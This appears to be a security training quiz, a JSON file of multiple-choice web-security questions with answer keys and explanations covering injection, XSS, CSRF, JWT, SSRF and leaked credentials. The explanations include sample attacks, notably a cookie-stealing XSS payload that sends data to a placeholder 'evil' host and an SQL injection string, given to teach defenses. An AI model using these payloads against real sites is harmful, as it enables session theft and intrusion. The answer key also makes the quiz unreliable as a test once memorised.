@@ -1,0 +1,157 @@
+{
+  "topic": "security",
+  "questions": [
+    {
+      "id": "sec-sqli-0001",
+      "tier": 1,
+      "kind": "mc",
+      "prompt": "Which change best prevents SQL injection in `db.query(\"SELECT * FROM users WHERE name = '\" + name + \"'\")`?",
+      "options": [
+        "Escape single quotes in `name` with a regex",
+        "Use a parameterized query: `db.query(\"SELECT * FROM users WHERE name = $1\", [name])`",
+        "Limit `name` to 50 characters",
+        "Run the query as a read-only database user"
+      ],
+      "answer": 1,
+      "explanation": "Parameterized queries send SQL and data separately, so input is never parsed as SQL. Hand-rolled escaping misses edge cases; length limits and least privilege reduce damage but do not prevent injection.",
+      "learn": {
+        "summary": "Parameterized queries keep data out of the SQL parser; escaping and length limits are not reliable defenses.",
+        "card": "SQL injection happens when user input is glued into a SQL string, so the database parses part of the input as SQL code. A defense must make it impossible for input to change the query's structure. Consider which option separates code from data entirely, and which only make attacks harder or less damaging.",
+        "deepDive": "With string concatenation, `name = \"' OR '1'='1\"` yields `WHERE name = '' OR '1'='1'`, which returns every user. Worse payloads can read other tables via UNION or modify data.\n\nParameterized (prepared) statements send the query text with placeholders, and the values travel separately. The database never parses the values as SQL:\n```js\nawait db.query('SELECT * FROM users WHERE name = $1', [name]);\n```\nRegex escaping breaks on encodings, backslashes and database-specific quirks, and numeric contexts need no quotes at all. Length limits stop few payloads. A read-only user is good defense in depth but still allows data theft.\n\nNote: identifiers such as table and column names cannot be parameterized, so allowlist them instead."
+      }
+    },
+    {
+      "id": "sec-hash-0002",
+      "tier": 1,
+      "kind": "mc",
+      "prompt": "How should a web app store user passwords?",
+      "options": [
+        "Encrypted with AES so admins can recover them",
+        "Hashed with a slow, salted password hashing function such as Argon2id, scrypt or bcrypt",
+        "Hashed with SHA-256",
+        "In plain text in a separate locked-down table"
+      ],
+      "answer": 1,
+      "explanation": "Password hashes must be one-way, unique per user (salted) and deliberately slow, so stolen hashes resist brute force. Fast hashes like SHA-256 can be guessed billions of times per second on GPUs; encryption is reversible.",
+      "learn": {
+        "summary": "Use Argon2id, scrypt or bcrypt: salted, slow, one-way. Never fast hashes or reversible encryption.",
+        "card": "Assume the user table will leak someday. The goal is that attackers still cannot recover passwords. Think about three properties: whether the stored value can be reversed, whether two users with the same password get the same stored value, and how many guesses per second an attacker with GPUs could test against it.",
+        "deepDive": "Requirements:\n- One-way: no key to steal. That rules out AES, since a leaked key reveals every password.\n- Salted: a random per-user salt makes identical passwords hash differently and defeats precomputed rainbow tables.\n- Slow and memory-hard: tunable cost so each guess takes about 50–250 ms and lots of memory, making GPU and ASIC cracking expensive.\n\nSHA-256 is fast by design, so a GPU computes billions per second and common passwords fall instantly even with salts.\n\n```python\nfrom argon2 import PasswordHasher\nph = PasswordHasher()           # Argon2id, sane defaults\nh = ph.hash(password)          # salt included in h\nph.verify(h, attempt)\n```\nAlso: rehash when you raise the cost parameters, rate-limit logins, and check new passwords against known breached-password lists."
+      }
+    },
+    {
+      "id": "sec-xss-0003",
+      "tier": 2,
+      "kind": "mc",
+      "prompt": "A comment page renders user comments with `element.innerHTML = comment.text`. What is the risk and the primary fix?",
+      "options": [
+        "Slow rendering; use a virtual DOM",
+        "Stored XSS: a comment containing `<img src=x onerror=...>` runs script in other users' browsers; render with textContent or contextual output encoding",
+        "CSRF; add a CSRF token to the form",
+        "SQL injection; parameterize the comment insert"
+      ],
+      "answer": 1,
+      "explanation": "innerHTML parses the comment as HTML, so attacker markup executes for every viewer (stored XSS). Insert it as text (textContent) or encode it for the HTML context. A Content Security Policy adds defense in depth.",
+      "learn": {
+        "summary": "XSS: untrusted data interpreted as HTML/JS. Encode for the output context; use textContent; add CSP.",
+        "card": "The comment text was written by some user and is shown to every other user. `innerHTML` tells the browser to parse a string as HTML markup, including tags and event-handler attributes. Think about what an attacker could put in a comment, what happens when a victim views the page, and which DOM API treats a string as plain text instead.",
+        "deepDive": "Payload: `<img src=x onerror=\"fetch('//evil/c?'+document.cookie)\">`. Stored once, it runs in every viewer's session. It can steal tokens, act as the user, or rewrite the page.\n\nFixes:\n- Use `el.textContent = comment.text`, or a framework's default escaping (React's `{text}`, not `dangerouslySetInnerHTML`).\n- If rich text is required, sanitize with a vetted library (DOMPurify) using an allowlist.\n- Encode for the specific output context: HTML body, attribute, URL and JavaScript each need different rules.\n- Defense in depth: a CSP such as `script-src 'self'` blocks inline handlers, and HttpOnly cookies keep session cookies away from scripts.\n\nCSRF and SQL injection are different bugs; parameterizing the insert does not stop markup from being rendered later."
+      }
+    },
+    {
+      "id": "sec-csrf-0004",
+      "tier": 2,
+      "kind": "mc",
+      "prompt": "Your app authenticates with a session cookie. A malicious site auto-submits a hidden form to `POST /transfer` on your domain. Which defense stops this?",
+      "options": [
+        "SameSite=Lax/Strict session cookies plus a CSRF token checked on state-changing requests",
+        "HTTPS everywhere",
+        "Rate limiting /transfer",
+        "Hashing passwords with bcrypt"
+      ],
+      "answer": 0,
+      "explanation": "This is CSRF: the browser attaches your cookie to the cross-site request. SameSite cookies stop the browser from sending it on cross-site POSTs, and a per-session CSRF token that the attacker cannot read must accompany state changes.",
+      "learn": {
+        "summary": "CSRF exploits automatically attached cookies; defend with SameSite cookies and anti-CSRF tokens (or Origin checks).",
+        "card": "Browsers automatically attach cookies to requests sent to a site, even when another site triggers the request. So the victim's own session rides along with a forged request. A fix must let your server tell a request your own page made apart from one another site caused. Which option does that?",
+        "deepDive": "Attack: evil.com serves `<form action=\"https://bank.com/transfer\" method=POST>` plus auto-submit. The victim's browser sends the bank.com session cookie, and the transfer runs as the victim.\n\nDefenses:\n- `SameSite=Lax` (the browser default in most cases) or `Strict` cookies: not sent on cross-site POSTs.\n- Synchronizer token: the server embeds a random token in its own forms and checks it on POST. evil.com cannot read it because of the same-origin policy.\n- Check `Origin` or `Sec-Fetch-Site` headers on state-changing requests.\n- Never change state on GET.\n\nHTTPS protects confidentiality but does not stop the forged request. Rate limits slow the attack but do not prevent it. Password hashing is unrelated. APIs authenticated by `Authorization` headers instead of cookies are not CSRF-prone, since browsers do not attach them automatically."
+      }
+    },
+    {
+      "id": "sec-authz-0005",
+      "tier": 3,
+      "kind": "mc",
+      "prompt": "`GET /api/invoices/:id` checks that the caller is logged in, then returns the invoice by id. What vulnerability is this, and the fix?",
+      "options": [
+        "SQL injection; validate that id is numeric",
+        "Session fixation; rotate the session id at login",
+        "Open redirect; validate redirect URLs",
+        "Broken object-level authorization (IDOR): any user can read any invoice by changing the id; check that the invoice belongs to the caller's account on every access"
+      ],
+      "answer": 3,
+      "explanation": "Authentication proves who you are; this endpoint never checks whether you may see that invoice. Enforce ownership in the query, e.g. `WHERE id = $1 AND account_id = $2`, for every object access. Unguessable ids help but are not authorization.",
+      "learn": {
+        "summary": "IDOR/BOLA: authenticated but unauthorized object access. Scope every lookup to the caller's permissions.",
+        "card": "Authentication answers 'who are you?'. Authorization answers 'are you allowed to do this to this particular thing?'. The endpoint checks the first but takes the object id straight from the URL. Imagine a logged-in user changing that id by one. What do they get back, and which check is missing?",
+        "deepDive": "Insecure direct object reference, also called broken object-level authorization, is #1 on the OWASP API Top 10. User A requests `/api/invoices/1042`, edits it to `1043`, and reads B's invoice.\n\nFix: authorize per object, ideally in the data access layer so it cannot be forgotten:\n```sql\nSELECT * FROM invoices WHERE id = $1 AND account_id = $2; -- $2 from the session, never the request\n```\nReturn 404 rather than 403 to avoid confirming the object exists. Centralize the check in a policy layer or row-level security, and add tests where user A tries user B's ids.\n\nUUIDs make ids harder to guess but leak through URLs, logs and shared links. Obscurity is not authorization. Numeric validation does not help here, since the attacker's id is a perfectly valid number."
+      }
+    },
+    {
+      "id": "sec-jwt-0006",
+      "tier": 3,
+      "kind": "mc",
+      "prompt": "A service verifies JWTs by reading the `alg` field from the token header and using it to check the signature. Why is this dangerous?",
+      "options": [
+        "An attacker can set alg to `none`, or switch RS256 to HS256 and sign with the public key as an HMAC secret, so forged tokens verify",
+        "JWTs cannot carry an alg field",
+        "It makes verification slower",
+        "It leaks the private key to the client"
+      ],
+      "answer": 0,
+      "explanation": "The header is attacker-controlled. Trusting its alg enables 'none' (no signature) and algorithm-confusion attacks. Pin the expected algorithm and key server-side, and also validate exp, iss and aud.",
+      "learn": {
+        "summary": "Never let the token choose its verification algorithm; pin algorithm and key, and validate standard claims.",
+        "card": "A JWT has three parts: a header, a payload and a signature. The header is written by whoever made the token, and an attacker can craft their own token. If the verifier lets the header decide how to check the signature, the attacker effectively chooses the rules of the check. Think about which choices would make a forged token pass.",
+        "deepDive": "Two classic attacks:\n- `alg: none`: some libraries accepted unsigned tokens when the header said so.\n- Algorithm confusion: the server expects RS256 (verify with an RSA public key). The attacker sets HS256 and computes an HMAC using the public key bytes, which are public, as the secret. A naive verifier HMAC-verifies with that same key, and the forgery passes.\n\nFix:\n```js\njwt.verify(token, publicKey, { algorithms: ['RS256'], issuer: 'https://auth.example', audience: 'api' });\n```\nAlso check `exp` and `nbf` with small clock skew, keep tokens short-lived, rotate keys via `kid` plus a JWKS allowlist, and do not put secrets in the payload, which is only base64-encoded, not encrypted."
+      }
+    },
+    {
+      "id": "sec-ssrf-0007",
+      "tier": 4,
+      "kind": "mc",
+      "prompt": "A feature fetches a user-supplied URL to generate link previews, from a server running in a cloud VPC. What is the main risk and the strongest mitigation?",
+      "options": [
+        "XSS in the preview; escape the title",
+        "DNS cache poisoning; use a public resolver",
+        "Slowloris; add a timeout",
+        "SSRF: the server can be pointed at internal addresses such as 169.254.169.254 (cloud metadata) or internal services; resolve and block private/link-local ranges at connect time, and run the fetcher in an isolated egress-only network"
+      ],
+      "answer": 3,
+      "explanation": "Server-side request forgery lets attackers make your server request internal endpoints, such as the metadata service for credentials. Validate the resolved IP at connect time (checking only the URL string misses DNS rebinding and redirects), block private ranges, and isolate the fetcher's network.",
+      "learn": {
+        "summary": "SSRF: user-controlled URLs make your server reach internal targets. Validate resolved IPs at connect time and isolate egress.",
+        "card": "Your server sits inside a private network that outsiders cannot reach directly, with internal services and a cloud metadata endpoint. If a user can choose which URL your server fetches, they can make your server do the reaching for them. Think about which targets would be most valuable, and why simply checking the URL text before fetching is not enough.",
+        "deepDive": "Targets: `http://169.254.169.254/latest/meta-data/iam/...` on AWS IMDSv1 returns instance credentials. Internal admin panels, Redis or Elasticsearch on private IPs, and `file://` or `gopher://` schemes are also at risk.\n\nWhy string checks fail: `http://evil.com` can resolve to 10.0.0.5 (DNS rebinding between check and use), redirect to an internal IP, or encode IPs oddly (`http://0x7f.1`, IPv6-mapped addresses).\n\nMitigations:\n- Allow only http and https, then resolve the host and validate the IP that is actually connected to (custom dialer or agent). Block loopback, private, link-local and the metadata ranges. Re-validate on every redirect, or disable redirects.\n- Run the fetcher in an isolated subnet whose egress only reaches the internet.\n- Enforce IMDSv2 (session tokens) in the cloud.\n- Cap timeouts and response sizes, and never return raw responses."
+      }
+    },
+    {
+      "id": "sec-secrets-0008",
+      "tier": 5,
+      "kind": "mc",
+      "prompt": "An AWS access key was committed to a public GitHub repo 10 minutes ago. What should you do first?",
+      "options": [
+        "Force-push to remove the commit from history",
+        "Revoke/rotate the key immediately, then review CloudTrail for its use, then clean history and add secret scanning",
+        "Make the repository private",
+        "Add the file to .gitignore"
+      ],
+      "answer": 1,
+      "explanation": "Public secrets are scraped within minutes, so assume the key is compromised. Revoking it is the only step that stops abuse. Then investigate usage in audit logs, and only afterwards clean history and add pre-commit or push-protection scanning.",
+      "learn": {
+        "summary": "Leaked credential response: revoke first, investigate second, clean up and prevent third.",
+        "card": "Automated scanners watch public GitHub pushes and harvest credentials within minutes. Removing the commit or hiding the repository changes what people can see from now on, but not what has already been copied. Ask which action actually makes the leaked value useless, and what order the remaining steps should follow.",
+        "deepDive": "Order matters:\n1. Contain: deactivate and rotate the key in IAM now, and deploy the replacement. This is the only step that stops an attacker who already has it.\n2. Investigate: search CloudTrail for activity by that access key id since the commit time, looking for new IAM users, EC2 instances (crypto-mining is typical) or S3 reads. Check billing.\n3. Eradicate: remove the secret from history with git filter-repo or BFG and invalidate forks or caches where possible. GitHub support can purge cached views.\n4. Prevent: enable GitHub push protection and secret scanning, pre-commit hooks such as gitleaks, short-lived credentials (OIDC or IAM roles instead of static keys), and least-privilege policies.\n\nForce-pushing or making the repo private first wastes the critical minutes, and the key is likely already copied. A .gitignore entry does nothing for already-committed files."
+      }
+    }
+  ]
+}
